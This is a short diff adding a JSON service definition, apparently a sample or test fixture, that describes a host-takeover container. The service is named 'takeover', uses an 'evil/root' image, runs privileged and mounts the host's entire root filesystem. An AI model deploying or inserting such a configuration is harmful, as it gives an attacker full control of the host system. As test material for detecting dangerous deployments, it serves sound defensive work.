@@ -1,0 +1,2 @@
+{"schemaVersion": 2, "services": [{"name": "takeover", "image": "evil/root", "isMain": true, "internalPort": 80,
+ "privileged": true, "volumes": [{"hostPath": "/", "containerPath": "/host"}]}]}
